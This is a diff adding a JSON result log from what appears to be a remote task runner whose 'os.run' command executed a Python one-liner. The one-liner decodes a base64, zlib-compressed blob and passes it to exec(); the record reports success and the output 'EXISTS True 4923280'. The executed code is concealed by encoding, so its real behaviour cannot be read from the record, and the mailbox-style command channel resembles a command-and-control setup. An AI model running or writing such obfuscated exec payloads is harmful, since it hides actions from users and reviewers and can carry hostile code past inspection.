@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261202-v7-pubkey-001",
+  "replyTo": "task-20261202-v7-pubkey-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-02T14:47:08.570471+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNptksmSokAQhu8+BTc0aFdaGieiD+wCsrUbdhgxIVhC2VCFVCHI0zf2HOYwk6fML5fIjD9hXuCSMqSKihLHgJAXTHqXEudMcaJpBiMG/qnwu7Dnb2XmnWGHT5M1w3SZjqxMhbG1ww88Isc0ZfMquXLydUu/oLGoJ7IUaLokeYoUiNIzryR252vSRFra603M13i7aZGhB6IbHVH+6VHLEjPIWaqf6nzVJsC18n0qqqGhyZO10eLs89VZZEtQPMJI8WeGwnGTXaimnDAWux0cCvyQs+9VbM1sHEeS7ZktXLReKuOZV6fnhh8vqW7hEAaENie9dPV56r5mutHMxf0RvV3zpICrDKP06tDS3mwLqidFmHI72H4QjQjboJTz6OxKVnjn3bVfzxJTXR64SxDVYH5ErTabl8uNV95O8afqyRPuxl+caPKRL2C+svnKAPpuv6reLjtNddUKE4dMg5R3ZJHufHg+okrBOmwer3tl6l+nrji+3HhhHM35QwAvOq7nwhWZQAuNhbYQ4vTAT4UG3BMjM+Ubrguuu6I2VSmQ5CP6EUdz1X/1YntPZfus8mtsQVSR4fqEzhFuxjAZ3t+GRRWNCpCzg1FdQgp+U9DQfjdk0Kvf/9tzTpoheaB4eBdG9enO9ooSItpntdBcb9bsC4PJ6PlaI9BAQkm/HvxFCaAEtqBjg943ndTX8g==')).decode())\nEXISTS True 4923280\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261202-181708.log",
+    "duration_ms": 1552,
+    "success": true
+  }
+}
